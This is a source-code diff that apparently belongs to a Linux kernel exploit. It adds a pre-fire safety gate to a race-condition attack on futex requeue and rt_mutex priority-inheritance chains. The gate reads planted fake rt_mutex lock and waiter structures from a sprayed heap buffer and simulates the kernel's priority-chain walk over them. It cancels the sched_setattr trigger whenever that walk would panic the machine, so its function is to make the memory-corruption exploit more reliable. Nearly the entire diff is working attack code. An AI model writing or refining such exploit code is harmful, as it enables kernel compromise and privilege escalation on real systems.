@@ -15,6 +15,7 @@
 #include "route/route_policy.hpp"
 #include "session/exploit_session.hpp"
 #include "race/trigger_guard.hpp"
+#include "race/walk_replay.hpp"
 #include "support/trial_log.hpp"
 
 #include <cstring>
@@ -461,13 +462,123 @@ namespace ghostlock::race {
                                 (rb_valid && rb_leftmost == 0) ? 1 : 0, canary,
                                 plant_chk.field, diff_n);
                     }
+                    /* pass6.9 (DIAGNOSIS14): the walk-replay pre-fire gate. Runs
+                     * the SAME rt_mutex_adjust_prio_chain replay over the ACTUAL
+                     * deposit bytes re-read above (the lock header + the planted
+                     * sentinel node) to catch the S9 class BEFORE the fire: a
+                     * node prio word that is no longer the sentinel (0xFFFFFFFF)
+                     * sorts the requeue LEFTMOST -> [703]
+                     * wake_up_process(init_task) -> image-indexed
+                     * sched_class->enqueue_task deref (the pass6.8 panic). Pure
+                     * memory (no syscall); the verdict + stamp are buffered here
+                     * and flushed after the critical section. */
+                    walkreplay::GateIn gin{};
+                    bool walk_safe = true;
+                    const char *walk_abort_field = nullptr;
+                    char walkline[192];
+                    walkline[0] = 0;
+                    {
+                        const unsigned char *pg =
+                                session::g_exploit_session.heap.skb_buffer.get();
+                        if (pg == nullptr) {
+                            walk_safe = false;
+                            walk_abort_field = "chunk";
+                            (void) snprintf(
+                                    walkline, sizeof(walkline),
+                                    "WALKGATE arm_id=%d attempt=%d "
+                                    "verdict=UNSAFE field=chunk node_prio=0",
+                                    arm_id, seq);
+                        } else {
+                            const std::size_t lock_off =
+                                    memory::rt_mutex_plant_buf_off(
+                                            plant_lock, plant_sbase,
+                                            plant_delta);
+                            const std::size_t node_off =
+                                    memory::rt_mutex_plant_buf_off(
+                                            plant_node != 0
+                                                    ? plant_node
+                                                    : session::g_exploit_session
+                                                              .heap.current.fake_w0,
+                                            plant_sbase, plant_delta);
+                            if (lock_off + 0x20 > attack::kPayloadChunkSize ||
+                                node_off + 0x50 > attack::kPayloadChunkSize) {
+                                walk_safe = false;
+                                walk_abort_field = "window";
+                                (void) snprintf(
+                                        walkline, sizeof(walkline),
+                                        "WALKGATE arm_id=%d attempt=%d "
+                                        "verdict=UNSAFE field=window node_prio=0",
+                                        arm_id, seq);
+                            } else {
+                                const auto rd = [&pg](std::size_t off) {
+                                    std::uint64_t v = 0;
+                                    std::memcpy(&v, pg + off, 8);
+                                    return v;
+                                };
+                                const uintptr_t init_task =
+                                        static_cast<uintptr_t>(plant_spec.task_va);
+                                gin.task_va = plant_sbase + 0x40000;
+                                gin.stack_waiter_va = plant_sbase + 0x80000;
+                                gin.lock_va = plant_lock;
+                                gin.node_va = plant_node != 0
+                                                      ? plant_node
+                                                      : session::g_exploit_session
+                                                                .heap.current.fake_w0;
+                                gin.in0_va = plant_sbase + 0x100;
+                                gin.img_base = init_task &
+                                               ~static_cast<uintptr_t>(0xFFF);
+                                gin.img_end = gin.img_base + 0x1000;
+                                gin.lock_wait_lock = rd(lock_off + 0x00);
+                                gin.lock_root = rd(lock_off + 0x08);
+                                gin.lock_leftmost = rd(lock_off + 0x10);
+                                gin.lock_owner = rd(lock_off + 0x18);
+                                gin.node_pc = rd(node_off + 0x00);
+                                gin.node_right = rd(node_off + 0x08);
+                                gin.node_left = rd(node_off + 0x10);
+                                gin.node_task = rd(node_off + 0x30);
+                                gin.node_lock = rd(node_off + 0x38);
+                                gin.node_prio = rd(node_off + 0x40);
+                                /* The stack waiter (task->pi_blocked_on) is the
+                                 * kernel-stack rt_mutex_waiter the trigger blocks
+                                 * on: its wake target is init_task (image) and its
+                                 * tree_entry carries the W1 relink (pc = the page
+                                 * value node, left = the relink target). Modelled
+                                 * inside the in0 window so the rb_erase W1 write
+                                 * resolves to a known region. */
+                                gin.sw_pc = gin.in0_va;
+                                gin.sw_right = 0;
+                                gin.sw_left = gin.in0_va + 0x10;
+                                gin.sw_task = init_task;
+                                gin.sw_lock = plant_lock;
+                                gin.sw_prio = 140;
+                                gin.task_prio = 120 + consumer_nice;
+                                const walkreplay::Verdict gv =
+                                        walkreplay::walk_gate(gin);
+                                walk_safe = gv.safe;
+                                walk_abort_field = gv.safe ? nullptr : gv.field;
+                                (void) snprintf(
+                                        walkline, sizeof(walkline),
+                                        "WALKGATE arm_id=%d attempt=%d "
+                                        "verdict=%s field=%s src=%s "
+                                        "node_prio=%016llx lock_root=%016llx "
+                                        "lock_owner=%016llx",
+                                        arm_id, seq,
+                                        gv.safe ? "SAFE" : "UNSAFE",
+                                        gv.field ? gv.field : "-",
+                                        gv.src ? gv.src : "-",
+                                        (unsigned long long) gin.node_prio,
+                                        (unsigned long long) gin.lock_root,
+                                        (unsigned long long) gin.lock_owner);
+                            }
+                        }
+                    }
                     long sched_ret = -1;
                     int sched_errno = 0;
                     long long t_arm = 0;
                     long long t_after = 0;
                     char trig_line[256];
                     trig_line[0] = 0;
-                    if (plant_chk.ok) {
+                    if (plant_chk.ok && walk_safe) {
                         /* stamp (buffered) -> arm: the freshest snapshot */
                         (void) snprintf(
                                 trig_line, sizeof(trig_line),
@@ -518,12 +629,32 @@ namespace ghostlock::race {
                         race->consumer_inflight.store(0);
                         break;
                     }
-                    /* flush the buffered stamps (page-liveness + trigger), then
-                     * the uniform audit and the measured deltas (deposit ->
-                     * re-read -> arm). The SYSPOST is the process-survived-the-
-                     * syscall outcome (Part 2.4); the W1 verify that follows
-                     * carries the same arm_id (Part 2.4). */
+                    if (!walk_safe) {
+                        /* pass6.9 (DIAGNOSIS14): the plant windows are intact
+                         * but the walk-replay over the ACTUAL bytes is not
+                         * walk-safe (the S9 class: a node prio that is no longer
+                         * the sentinel sorts the requeue leftmost -> the [703]
+                         * wake -> image-indexed enqueue_task deref). No syscall
+                         * was issued: abort BEFORE the fire. */
+                        pr_info("%s\n", pageline);
+                        pr_info("%s\n", walkline);
+                        pr_warning("TRIGGER-GUARD ABORT arm_id=%d attempt=%d "
+                                   "reason=walk-replay-unsafe:%s "
+                                   "requeue_errno=%d\n",
+                                   arm_id, seq,
+                                   walk_abort_field ? walk_abort_field : "?",
+                                   race->requeue_errno.load());
+                        race->consumer_go.store(0);
+                        race->consumer_inflight.store(0);
+                        break;
+                    }
+                    /* flush the buffered stamps (page-liveness + walk-gate +
+                     * trigger), then the uniform audit and the measured deltas
+                     * (deposit -> re-read -> arm). The SYSPOST is the
+                     * process-survived-the-syscall outcome (Part 2.4); the W1
+                     * verify that follows carries the same arm_id (Part 2.4). */
                     pr_info("%s\n", pageline);
+                    pr_info("%s\n", walkline);
                     pr_info("%s\n", trig_line);
                     pr_info("SYSPOST tag=sched_setattr arm_id=%d attempt=%d "
                             "ret=%ld errno=%d t=%lldus\n",
